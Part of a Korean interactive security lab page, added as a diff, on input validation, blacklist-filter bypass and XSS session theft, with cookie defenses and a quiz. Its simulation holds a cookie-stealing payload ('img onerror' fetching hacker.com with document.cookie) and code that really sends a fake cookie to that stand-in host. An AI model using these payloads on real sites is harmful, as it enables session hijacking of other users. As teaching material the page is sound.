+      <li><strong>3. 아예 JWT 토큰 방식을 쓸 경우:</strong> 최신 스택(특히 모바일 겸용)은 세션 쿠키를 버리고 `JWT`를 씁니다. 이땐 브라우저의 지갑(Cookie)에 의존하지 않고, 직접 토큰을 로컬스토리지에 저장한 뒤 <code>headers: { 'Authorization': 'Bearer 토큰문자열' }</code> 처럼 수동 코딩으로 편지에 우표를 붙이듯 전송합니다. 이런 경우엔 HttpOnly나 withCredentials 옵션 자체가 무관해집니다.</li>
+    </ul>
+  </div>
+</div>
+
+<div class="cw">
+  <div class="cg"><span class="cnt">In [6]</span><button class="rbtn" id="rb6" onclick="runCell(6)">▶</button></div>
+  <div class="cb">
+    <div class="cc">
+      <div class="ch"><span class="lt py">Python</span><span class="cf">secure_session_defense.py</span></div>
+      <div class="cd"><span class="cm"># [방어 구현: 보안 쿠키 파라미터 적용]</span>
+
+<span class="kw">def</span> <span class="fn">secure_login</span>():
+    <span class="cm"># HttpOnly=True 로 XSS의 document.cookie 스캐닝 원천 차단</span>
+    <span class="cm"># Secure=True 로 외부 와이파이 네트워크 감청 방어</span>
+    <span class="fn">return</span> <span class="st">"Set-Cookie: SESSION=vQz20; HttpOnly=True; Secure=True; SameSite=Strict"</span>
+</div>
+    </div>
+    <div class="ow">
+      <div class="oc" id="out6" style="display:none">
+        <div class="oh"><span>Out [6]</span><span style="margin-left:auto;color:var(--g)">● 실행 완료</span></div>
+        <div class="ob"><span class="om">시스템 보안 검증: </span><span style="color:var(--g)">✅ 매우 안전함!</span>
+해커가 아무리 교묘하게 XSS 공격을 성공시켜서 <span style="color:var(--o);">fetch('stealer.com?c=' + document.cookie)</span> 같은 스크립트를 기동시키더라도, 
+`HttpOnly` 방패 덕분에 브라우저 엔진이 스크립트 단의 쿠키 조회를 원천 차단해 버립니다.
+결국 해커의 서버로는 텅 빈 깡통 결과("")만 전송되며 <strong>절대 세션 ID 원본을 탈취할 수 없습니다.</strong></div>
+      </div>
+    </div>
+  </div>
+</div>
+
+
+<!-- ====== STEP 6 ====== -->
+<div class="sb" id="step6">
+  <div class="sb-num">STEP 6</div>
+  <div class="sb-ttl">마무리 점검 퀴즈</div>
+  <div class="sb-ln"></div>
+</div>
+
+<div class="qz">
+  <div class="qz-q">Q1. 보안상 가장 안전하고 실무에서 널리 지향하는 입력값 검증(Validation) 전략은 어떤 방식인가요?</div>
+  <div class="qz-opts" id="q1o">
+    <div class="qz-o" onclick="chk(1,this,false)">A. 금지어 목록을 만들어서 해당 단어들만 거르는 블랙리스트(Blacklist) 방식</div>
+    <div class="qz-o" onclick="chk(1,this,false)">B. 브라우저의 프론트엔드 HTML/자바스크립트로만 검증을 마치는 클라이언트 기반 독립 방식</div>
+    <div class="qz-o" onclick="chk(1,this,true)">C. 오직 허가된 정규식/포맷의 데이터 유입만 정상 처리하는 백엔드 서버 화이트리스트(Whitelist) 방식</div>
+    <div class="qz-o" onclick="chk(1,this,false)">D. 아무런 검증을 하지 않고 DB에 저장할 때만 암호화 하는 방식</div>
+  </div>
+  <div class="qz-fb" id="qf1"></div>
+</div>
+
+<div class="qz">
+  <div class="qz-q">Q2. 다른 유저의 가상 지갑(브라우저 저장소)에 보관된 사용자 출입증(세션 ID)에 은밀하게 자바스크립트를 심어 빼돌리는 공격 기법과, 그것을 백방어하는 필수 쿠키 헤더 옵션을 짝지은 것은?</div>
+  <div class="qz-opts" id="q2o">
+    <div class="qz-o" onclick="chk(2,this,true)">A. 공격: XSS (Cross-Site Scripting) ─ 방어 옵션: HttpOnly=True</div>
+    <div class="qz-o" onclick="chk(2,this,false)">B. 공격: SQL Injection ─ 방어 옵션: Secure=True</div>
+    <div class="qz-o" onclick="chk(2,this,false)">C. 공격: Brute Force ─ 방어 옵션: Max-Age=3600</div>
+    <div class="qz-o" onclick="chk(2,this,false)">D. 공격: CSRF ─ 방어 옵션: domain=.google.com</div>
+  </div>
+  <div class="qz-fb" id="qf2"></div>
+</div>
+
+<div class="qz">
+  <div class="qz-q">Q3. 다음은 로그인 시스템에 관한 설명입니다. 가장 올바른 문장은 무엇일까요?</div>
+  <div class="qz-opts" id="q3o">
+    <div class="qz-o" onclick="chk(3,this,false)">A. 클라이언트(HTML 등)에 max-length 나 required 속성이 있다면 서버에서는 중복으로 길이 검증을 다시 구현할 필요가 없다.</div>
+    <div class="qz-o" onclick="chk(3,this,true)">B. XSS 공격은 해커가 DB를 직접 뚫는게 아니라 취약한 게시판 같은 경로를 거쳐 간접적으로 평범한 사용자(피해자) 브라우저를 타격하여 탈취하는 목적이 강하다.</div>
+    <div class="qz-o" onclick="chk(3,this,false)">C. 세션 ID는 평생 고정되어야 나중에 재접속할 때 빠르게 사용자 인증을 할 수 있어 편리하다.</div>
+    <div class="qz-o" onclick="chk(3,this,false)">D. 블랙리스트 검증 모델은 새로운 해킹 우회 기법에 가장 유연하게 대응할 수 있는 최강의 방식이다.</div>
+  </div>
+  <div class="qz-fb" id="qf3"></div>
+</div>
+
+<div class="fin" id="fin">
+  <div class="fi">🎓</div>
+  <div class="ft">실습 모두 완료!</div>
+  <div class="fs">validation_session_lab.ipynb · 전 단계 수료<br>클라이언트 우회 한계, 백엔드 블랙/화이트리스트 구조, 그리고 세션 탈취 및 HttpOnly를 통한 안전한 세션 방어 구조를 완벽히 숙지하셨습니다.</div>
+</div>
+
+</div><!-- /nb -->
+
+<script>
+// ── Cell runner
+function runCell(n){
+  const b=document.getElementById('rb'+n);
+  if(!b) return;
+  b.classList.add('running'); b.textContent='◌';
+  setTimeout(()=>{
+    b.classList.remove('running'); b.classList.add('ran'); b.textContent='✓';
+    const o=document.getElementById('out'+n);
+    if(o){o.style.display='block';o.classList.add('anim');}
+    if(n === 2 || n === 3) document.getElementById('sp2')?.classList.add('done');
+    if(n === 6) document.getElementById('sp5')?.classList.add('done');
+  },550+Math.random()*350);
+}
+function runAll(){[2,3,6].forEach((n,i)=>setTimeout(()=>runCell(n),i*420));}
+
+// ── Steps
+function goStep(n){
+  const el=document.getElementById('step'+n);
+  if(el) el.scrollIntoView({behavior:'smooth',block:'start'});
+  document.querySelectorAll('.s-pill').forEach((p,i)=>{
+    p.classList.remove('active','done');
+    if(i+1<n) p.classList.add('done');
+    if(i+1===n) p.classList.add('active');
+  });
+}
+
+// ── Challenge 1 (Client Bypass limit)
+function tryC1(){
+  const val = document.getElementById('c1_input').value;
+  const res = document.getElementById('c1_res');
+  res.classList.remove('anim');
+  void res.offsetWidth; // trigger reflow
+  
+  if(val.length > 5){
+    res.innerHTML = `<div class="res-g anim"><span style="color:#f85149;font-weight:700">🎉 Challenge 1 클리어! (프론트엔드 우회 성공)</span><br><br>
+<span style="color:#e3b341">백엔드 서버 수신 값:</span> "${val}" (길이: ${val.length}자)<br>
+<span style="color:#6e7681">사용자가 브라우저 HTML 속성을 고쳐 5자 제한을 무력화시켰습니다. 서버사이드 검증 로직이 한 번 더 쳐내지 않으면 DB 에러나 Buffer Overflow 등의 원인이 됩니다.</span></div>`;
+    document.getElementById('sp1')?.classList.add('done');
+  } else {
+    res.innerHTML = `<div class="res-y anim"><span style="color:#e3b341;font-weight:700">검증 통과</span> — 현재 ${val.length}글자 제출됨.<br><span style="color:var(--mu);font-size:11px">F12 개발자 도구를 이용해 Elements 탭에서 입력창의 <code>maxlength="5"</code> 부분을 삭제하거나 숫자를 늘려보세요!</span></div>`;
+  }
+}
+
+// ── Challenge 2 (Blacklist Bypass)
+function tryC2(){
+  const val = document.getElementById('c2_input').value;
+  const res = document.getElementById('c2_res');
+  // Simple fake backend replacing <script> literally
+  const serverReceived = val.replace("<script>", "");
+  
+  // Checking if they bypassed
+  let bypassed = false;
+  // If they used varying case like <scRipt> or event handlers like <img onload...>
+  if(serverReceived.toLowerCase().includes("<script>") || serverReceived.match(/<[a-z]+\s+[^>]*on[a-z]+=/i)){
+    bypassed = true;
+  }
+
+  if (val === "" || val === "<script>") {
+     res.innerHTML = `<div class="res-y anim">입력값이 없거나, 블랙리스트 필터링에 의해 페이로드가 소멸(삭제)되었습니다. 서버 수신값: <code>${serverReceived}</code></div>`;
+     return;
+  }
+
+  if(bypassed) {
+    res.innerHTML = `<div class="res-v anim"><span style="color:#f85149;font-weight:700">☠️ 필터 우회! 보안 시스템 뚫림!</span><br><br>
+<span style="color:#e3b341" style="word-break:break-all">서버 수신 페이로드:</span> <code style="color:var(--y)">${serverReceived.replace(/</g,'&lt;').replace(/>/g,'&gt;')}</code><br>
+<span style="color:#6e7681">단순 블랙리스트 치환 방식은 조금의 변형 기법에도 속수무책으로 뚫립니다. 이것이 방어 시스템을 **화이트리스트** 기반으로 설계해야 하는 가장 큰 이유입니다.</span></div>`;
+    document.getElementById('sp3')?.classList.add('done');
+  } else {
+    res.innerHTML = `<div class="res-y anim">필터링에 걸리거나 공격 문맥이 아닙니다. 서버 수신값 분석: <code>${serverReceived.replace(/</g,'&lt;').replace(/>/g,'&gt;')}</code></div>`;
+  }
+}
+
+// ── Challenge 3 (Session Hijack Demo - Board Click)
+function delay(ms) { return new Promise(r => setTimeout(r, ms)); }
+let c3Started = false;
+async function tryC3(){
+  if(c3Started) return;
+  c3Started = true;
+
+  // 1. 게시글 열리기
+  const row = document.getElementById('malicious-row');
+  const post = document.getElementById('board-post');
+  const scriptBox = document.getElementById('injected-script');
+  const viewCount = document.getElementById('view-count');
+  const res = document.getElementById('c3_res');
+
+  row.classList.add('active');
+  viewCount.textContent = '2';
+
+  // STEP 3에서 입력된 댓글을 가져와 게시글 내용에 표시
+  const injected = document.getElementById('c2_input')?.value || '<img src=x onerror="fetch(\'http://hacker.com?c=\'+document.cookie)">';
+  scriptBox.textContent = injected || '<img src=x onerror="fetch(\'http://hacker.com?c=\'+document.cookie)">';
+
+  post.classList.add('open');
+
+  await delay(900);
+
+  // ── 실제 공격 실행 (F12 콘솔/네트워크 탭에서 확인 가능) ──
+  // 교육용 가짜 쿠키 설정
+  document.cookie = "PHPSESSID=Z9xXwP_SuperAdminCookie391; path=/";
+  const stolenCookie = document.cookie;
+
+  // 콘솔에 공격 과정 출력 (F12 → Console 탭)
+  console.group('%c🚨 [XSS Attack Simulation] 악성 스크립트 실행됨', 'color:#f85149;font-weight:bold;font-size:14px');
+  console.log('%c[1단계] document.cookie 읽기 성공', 'color:#e3b341;font-weight:bold');
+  console.log('%c   →  ' + stolenCookie, 'color:#ffffff;background:#1a1a1a;padding:2px 6px;border-radius:3px;font-family:monospace');
+  console.log('%c[2단계] 해커 서버로 데이터 전송 (fetch)', 'color:#e3b341;font-weight:bold');
+  console.log('%c   →  http://hacker.com/steal?c=' + stolenCookie, 'color:#ff6b6b;font-family:monospace');
+  console.log('%c[3단계] ✅ 전송 완료', 'color:#3fb950;font-weight:bold');
+  console.groupEnd();
+
+  // 실제 fetch 실행 (ERR_NAME_NOT_RESOLVED 발생하지만 Network 탭 기록용)
+  fetch(`http://hacker.com/steal?c=${encodeURIComponent(stolenCookie)}`).catch(()=>{});
+
+  res.innerHTML = `<span style="color:var(--mu)">📂 관리자(Admin)가 게시글을 열었습니다... 브라우저가 본문을 렌더링 중입니다.</span>`;
+  await delay(1200);
+  res.innerHTML += `<br><span style="color:var(--y)">[브라우저]: 본문 중 &lt;img src=x&gt; 태그 발견 → 이미지 로드 실패 → <strong style="color:var(--r)">onerror 이벤트 핸들러 자동 실행!</strong></span>`;
+  await delay(1000);
+  res.innerHTML += `<br><span style="color:var(--c)">[악성 스크립트]: <code>document.cookie</code> 읽기 → <code style="color:var(--y)">${stolenCookie}</code></span>`;
+  await delay(900);
+  res.innerHTML += `<br><span style="color:var(--c)">[악성 스크립트]: fetch 요청 전송 → <code style="color:var(--r)">http://hacker.com/steal?c=${stolenCookie}</code></span>`;
+  await delay(800);
+
+  res.innerHTML += `<div class="res-v anim" style="margin-top:12px;border:1px dashed var(--r);border-radius:4px;padding:12px">
+<span style="color:#f85149;font-weight:700">🚨 세션 탈취 성공! — 해커 서버 수신 로그</span><br><br>
+<span style="color:var(--mu)">GET </span><span style="color:var(--y)">/steal?c=</span><span style="color:white;font-weight:800;background:#f85149;padding:1px 6px;border-radius:3px">${stolenCookie}</span><br><br>
+<span style="color:#6e7681">관리자는 그저 게시글 하나를 읽었을 뿐입니다.<br>공격자는 이 세션 ID를 자신의 쿠키에 붙여넣고 사이트에 접속하면,<br><strong style="color:var(--tx)">비밀번호 없이 즉시 최고관리자 권한을 획득</strong>합니다.</span><br><br>
+<span style="color:var(--g);font-size:11px">💡 F12 → Console 탭과 Network 탭에서 실제 실행 과정을 직접 확인해보세요!</span>
+</div>`;
+  document.getElementById('sp4')?.classList.add('done');
+}
+
+// ── Quiz
+let qDone={1:false,2:false,3:false}, qScore=0;
+const qFB={
+  1:{ok:'정답! ✅',msg:'금지 목록은 영원히 우회 기법의 추격을 당합니다. 완전히 허용된 패턴(정규식)만 승인하는 Whitelist 방식이 보안 핵심 설계입니다.',c:'var(--g)'},
+  2:{ok:'정답! ✅',msg:'XSS는 사용자 브라우저에 자바스크립트를 투여하는 공격이며, 이 스크립트가 세션 쿠키를 훔쳐가는(document.cookie) 것을 원천 차단하는 가장 좋은 옵션이 HttpOnly 입니다.',c:'var(--g)'},
+  3:{ok:'정답! ✅',msg:'XSS 공격은 직접 DB 권한을 터는 SQL Injection과 달리, 정상적인 유저들간의 서비스 교류 흐름을 타겟으로 하여 피해를 입힙니다.',c:'var(--g)'},
+};
+function chk(n,el,ok){
+  if(qDone[n]) return;
+  qDone[n]=true;
+  document.querySelectorAll('#q'+n+'o .qz-o').forEach(o=>o.style.cursor='default');
+  const fb=document.getElementById('qf'+n);
+  if(ok){
+    el.classList.add('correct'); qScore++;
+    const f=qFB[n];
+    fb.innerHTML=`<span style="color:${f.c};font-weight:600">${f.ok}</span> <span style="color:var(--mu)">${f.msg}</span>`;
+    fb.classList.add('show');
+    document.getElementById('sp6')?.classList.add('done');
+    if(qScore===3) setTimeout(()=>{const fin=document.getElementById('fin');fin.classList.add('show','anim');},500);
+  } else {
+    el.classList.add('wrong');
+    fb.innerHTML=`<span style="color:var(--r)">오답 ❌</span> — <span style="color:var(--mu)">앞에 있는 실습 구역 설명을 다시 점검해보세요! 🔍</span>`;
+    fb.classList.add('show');
+    setTimeout(()=>{
+      qDone[n]=false;
+      document.querySelectorAll('#q'+n+'o .qz-o').forEach(o=>{o.style.cursor='pointer';if(o!==el){o.classList.remove('wrong','correct');}});
+    },1500);
+  }
+}
+</script>
+</body>
+</html>
